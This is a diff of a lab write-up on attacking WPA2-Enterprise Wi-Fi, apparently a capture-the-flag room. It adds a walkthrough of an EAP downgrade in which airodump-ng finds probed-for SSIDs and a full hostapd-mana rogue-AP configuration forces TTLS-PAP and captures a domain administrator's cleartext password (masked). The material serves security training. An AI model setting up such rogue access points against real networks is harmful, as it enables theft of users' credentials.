@@ -14,53 +14,8 @@ First, I checked the wlan interfaces available on the Lab Machine. Looked for wl
 user@ip-10-66-157-163:~$ sudo iw dev
 phy#65
 	Interface wlan63
-		ifindex 70
-		wdev 0x4100000001
-		addr 02:00:00:00:3f:00
-		type managed
-		txpower 23.00 dBm
-phy#64
-	Interface wlan62
-		ifindex 69
-		wdev 0x4000000001
-		addr 02:00:00:00:3e:00
-		type managed
-		txpower 23.00 dBm
-phy#62
-	Interface wlan60
-		ifindex 67
-		wdev 0x3e00000001
-		addr 02:00:00:00:3c:00
-		type managed
-		txpower 23.00 dBm
-phy#7
-	Interface wlan5
-		ifindex 12
-		wdev 0x700000001
-		addr 02:00:00:00:05:00
-		type managed
-		txpower 23.00 dBm
-phy#6
-	Interface wlan4
-		ifindex 11
-		wdev 0x600000001
-		addr 02:00:00:00:04:00
-		type managed
-		txpower 20.00 dBm
-phy#5
-	Interface wlan3
-		ifindex 10
-		wdev 0x500000001
-		addr 02:00:00:00:03:00
-		type managed
-		txpower 23.00 dBm
-phy#4
-	Interface wlan2
-		ifindex 9
-		wdev 0x400000001
-		addr 02:00:00:00:02:00
-		type managed
-		txpower 20.00 dBm
+#...
+#...
 phy#3
 	Interface wlan1
 		ifindex 8
@@ -327,7 +282,8 @@ bfcfd97d295f1490feb9fe82dfcf686a:7515db9e3627b538964c9524499ef915:e1
 EOF
 ```
 
-Used CyberChef's "To Base" recipe to convert tshark's decimal identifier values - 69 - to hexadecimal for hashcat - 45 for the first exchange. Same deal for decimal 64 to 40 in hexadecimal, 158 to 9e.   
+Used CyberChef's "To Base" recipe to convert tshark's decimal identifier values - 69 - to hexadecimal for hashcat - 45, 
+for the first exchange. Same deal for decimal 64 to 40 in hexadecimal, 158 to 9e.   
 <br /><img src="images/deci-to-hex.png" width="1000" /><br />
 
 
@@ -390,9 +346,10 @@ A: p*********
 
 ## Task 5: Enumerating the Accepted EAP Methods 
 
-Provided "CONTOSO\Administrator", a real account in this domain, I ran EAP_buster: 
+Provided "CONTOSO\Administrator", a real account in this domain, I ran EAP_buster. This attempts an authentication with each known available RADIUS server auth method and records the ones that the server is willing to begin.
 
 ```bash 
+#./EAP_buster.sh "${EAP_ESSID}" "${EAP_IDENTITY}" "${WIFI_INTERFACE}"
 user@ip-10-67-143-137:~$ sudo /root/tools/EAP_buster/EAP_buster.sh CorpNet 'CONTOSO\Administrator' wlan1
 
 EAP_buster by BlackArrow [https://github.com/blackarrowsec/EAP_buster]
@@ -421,7 +378,172 @@ supported      =>  EAP-FAST_OTP
 
 
 
-## Task 6: 
+## Task 6: Downgrading to a Cleartext Method 
+
+When a client asks a RADIUS server re: which authentication methods the server accepts, it already assumes the server is genuine (vs a MITM decoy / rogue immpersonator). If an attacker is able to impersonate the RADIUS server,  the client will treat the rogue server as the genuine one, and the rogue server can also choose which authentication method to offer. The rogue server will present the weakest method that the real server accepts instead of the method that the client expected.
+
+
+### Grabbing an SSID Not Broadcast by Current AP, but Remebered from Previous Use by Client Device 
+
+Devices accumulate saved networks over the years. A phones or laptop that was configured for a network during an office move or at a trade show might keep probing for that SSID long after the access point behind it was switched off.
+
+Used airodump-ng to see what network SSID's are being probed for. The below command returns ones that exist in the device's list of "known" or "remembered" networks: 
+```bash 
+user@ip-10-65-174-141:~$ sudo airodump-ng -c 44 wlan0mon
+
+ CH 44 ][ Elapsed: 2 mins ][ 2026-12-30 22:57 ][ WPA handshake: F0:9F:C2:71:22:17 
+
+ BSSID              PWR RXQ  Beacons    #Data, #/s  CH   MB   ENC CIPHER  AUTH ESSID
+
+ F0:9F:C2:71:22:1A  -25   0     1292        0    0  44   54e  WPA2 CCMP   MGT  CorpNet                         
+ F0:9F:CB:3F:BC:27  -25   0     1292       33    0  44   54   WPA2 CCMP   MGT  CorpNet-Legacy                  
+ F0:9F:C2:71:AF:2F  -25   0     1292     7108   34  44   54   WPA3 CCMP   OWE  FreeConnect                     
+ F0:9F:C2:71:22:17  -25   0     1292     1850   15  44   54e  WPA2 CCMP   MGT  CorpNet-Secure                  
+ F0:9F:C2:7A:33:28  -25   0     1292      449    3  44   54e  WPA2 CCMP   MGT  Branch-Tablets                  
+ F0:9F:C2:71:22:15  -25   0     1292      359    0  44   54e  WPA2 CCMP   MGT  CorpNet                         
+ F0:9F:C2:71:22:16  -25   0     1292      333    1  44   54e  WPA2 CCMP   MGT  Branch-Office                   
+ 02:00:00:00:22:00  -28   0     1293        0    0   1   54   OPN              Depot-Guest-Open                
+ 02:00:00:00:1F:00  -28 100     1293        8    0   1   54   OPN              Depot-Secure                    
+ 02:00:00:00:24:00  -28   0     1293      104    0   1   54   WPA3 CCMP   OWE  Depot-Guest-Secure              
+
+ BSSID              STATION            PWR    Rate    Lost   Frames  Notes  Probes
+
+ (not associated)   B4:99:BA:6F:F9:45  -49    0 - 6      0       78         Office-WiFi,Jason                   
+Quitting...
+#...several attempts with not seeing CorpNet-Mobile, 
+#... then finally, it showed up: 
+user@ip-10-65-174-141:~$ sudo airodump-ng -c 44 wlan0mon
+
+
+ CH 44 ][ Elapsed: 1 min ][ 2026-12-30 23:02 ][ WPA handshake: F0:9F:C2:71:22:17 
+
+ BSSID              PWR RXQ  Beacons    #Data, #/s  CH   MB   ENC CIPHER  AUTH ESSID
+
+ F0:9F:C2:71:22:1A  -25   0      833        0    0  44   54e  WPA2 CCMP   MGT  CorpNet                         
+ F0:9F:CB:3F:BC:27  -25   0      833       18    0  44   54   WPA2 CCMP   MGT  CorpNet-Legacy                  
+ 02:00:00:00:22:00  -28   0      833        0    0   1   54   OPN              Depot-Guest-Open                
+ 02:00:00:00:1F:00  -28 100      833        7    0   1   54   OPN              Depot-Secure                    
+ 02:00:00:00:24:00  -28   0      833       73    0   1   54   WPA3 CCMP   OWE  Depot-Guest-Secure              
+ F0:9F:C2:7A:33:28  -25   0      833      249    4  44   54e  WPA2 CCMP   MGT  Branch-Tablets                  
+ F0:9F:C2:71:22:15  -25   0      833      239    0  44   54e  WPA2 CCMP   MGT  CorpNet                         
+ F0:9F:C2:71:22:16  -25   0      833      169    1  44   54e  WPA2 CCMP   MGT  Branch-Office                   
+ F0:9F:C2:71:22:17  -25   0      833     1455   18  44   54e  WPA2 CCMP   MGT  CorpNet-Secure                  
+ F0:9F:C2:71:AF:2F  -25   0      833     5627   83  44   54   WPA3 CCMP   OWE  FreeConnect                     
+
+ BSSID              STATION            PWR    Rate    Lost   Frames  Notes  Probes
+
+(not associated)    42:1A:24:D0:00:A9  -49    0 - 6      0       32         CorpNet-Mobile  
+Quitting...
+user@ip-10-65-174-141:~$ 
+```
+
+### Setting Up the Rogue AP 
+
+This room uses <a href="https://github.com/sensepost/hostapd-mana" target="_blank">Hostapd-mana</a> to run a rogue access point that offers an authentication method of our choosing. 
+
+Setting up the configuration file & the cert files it refereces for hostapd-mana: 
+
+```bash 
+user@ip-10-65-174-141:~$ mkdir -p /tmp/downgrade && cd /tmp/downgrade
+user@ip-10-65-174-141:/tmp/downgrade$ sudo cp /var/thm-wifi-lab/certs/ca.crt /var/thm-wifi-lab/certs/server.crt /var/thm-wifi-lab/certs/server.key .
+user@ip-10-65-174-141:/tmp/downgrade$ sudo cp /etc/hostapd-wpe/certs/dh dh.pem
+user@ip-10-65-174-141:/tmp/downgrade$ ls
+ca.crt  dh.pem  mana.conf  server.crt  server.key
+user@ip-10-65-174-141:/tmp/downgrade$ cat mana.conf 
+interface=wlan1
+ssid=CorpNet-Mobile
+channel=44
+hw_mode=a
+wpa=2
+wpa_key_mgmt=WPA-EAP
+rsn_pairwise=CCMP
+ieee8021x=1
+eap_server=1
+eap_user_file=/tmp/downgrade/eap_user
+ca_cert=/tmp/downgrade/ca.crt
+server_cert=/tmp/downgrade/server.crt
+private_key=/tmp/downgrade/server.key
+dh_file=/tmp/downgrade/dh.pem
+mana_wpe=1
+mana_credout=/tmp/downgrade/creds.txt
+user@ip-10-65-174-141:/tmp/downgrade$ printf '*\tTTLS\n' > eap_user
+user@ip-10-65-174-141:/tmp/downgrade$ cat eap_user 
+*	TTLS
+user@ip-10-65-174-141:/tmp/downgrade$ 
+```
+
+The eap_user file here contains a single line with "*" and "TTLS", so the rogue will accept any identity and offer exactly one outer method. 
+
+A client that wants to negotiate PEAP with the real server will not get PEAP as an option here. If the configuration on the device permits it, the client will fall back to TTLS.
+
+Reset the intergface wlan1 to make sure it's "type managed", to mimic normal operation: 
+```bash 
+user@ip-10-65-174-141:/tmp/downgrade$ sudo ip link set wlan1 down
+user@ip-10-65-174-141:/tmp/downgrade$ sudo iw dev wlan1 set type managed 
+user@ip-10-65-174-141:/tmp/downgrade$ sudo ip link set wlan1 up
+```
+
+Then started the rogue AP using hostapd-mana: 
+
+```bash 
+user@ip-10-65-174-141:~$ sudo /root/tools/hostapd-mana/hostapd/hostapd /tmp/downgrade/mana.conf
+Configuration file: /tmp/downgrade/mana.conf
+MANA: Captured credentials will be written to file '/tmp/downgrade/creds.txt'.
+Using interface wlan1 with hwaddr 02:00:00:00:01:00 and ssid "CorpNet-Mobile"
+wlan1: interface state UNINITIALIZED->ENABLED
+wlan1: AP-ENABLED 
+
+wlan1: STA 42:1a:24:d0:00:a9 IEEE 802.11: authenticated
+wlan1: STA 42:1a:24:d0:00:a9 IEEE 802.11: associated (aid 1)
+wlan1: CTRL-EVENT-EAP-STARTED 42:1a:24:d0:00:a9
+wlan1: CTRL-EVENT-EAP-PROPOSED-METHOD vendor=0 method=1
+
+MANA EAP Identity Phase 0: CONTOSO\anonymous
+wlan1: CTRL-EVENT-EAP-PROPOSED-METHOD vendor=0 method=21
+
+MANA EAP Identity Phase 1: CONTOSO\Administrator
+MANA EAP TTLS-PAP | CONTOSO\\Administrator:S************@
+Segmentation fault
+
+#as mentioned in the Task, running this version of hostapd a second time will result in the errors below: 
+user@ip-10-65-174-141:~$ sudo /root/tools/hostapd-mana/hostapd/hostapd /tmp/downgrade/mana.conf
+Configuration file: /tmp/downgrade/mana.conf
+MANA: Captured credentials will be written to file '/tmp/downgrade/creds.txt'.
+Using interface wlan1 with hwaddr 02:00:00:00:01:00 and ssid "CorpNet-Mobile"
+Failed to set beacon parameters
+Interface initialization failed
+wlan1: interface state UNINITIALIZED->DISABLED
+wlan1: AP-DISABLED 
+wlan1: Unable to setup interface.
+wlan1: interface state DISABLED->DISABLED
+wlan1: AP-DISABLED 
+hostapd_free_hapd_data: Interface wlan1 wasn''t started
+nl80211: deinit ifname=wlan1 disabled_11b_rates=0
+
+user@ip-10-65-174-141:~$ cat /tmp/downgrade/creds.txt 
+[TTLS-PAP]	CONTOSO\\Administrator:S************@
+user@ip-10-65-174-141:~$ 
+```
+<br />
+
+
+#### Q: What is the password of the CONTOSO\Administrator account?
+A: S*************
+
+#### Q: Which EAP identity does the client send before the tunnel exists?
+A: CONTOSO\anonymous
+
+
+
+
+
+
+
+
+
+
+
+
 
 
 
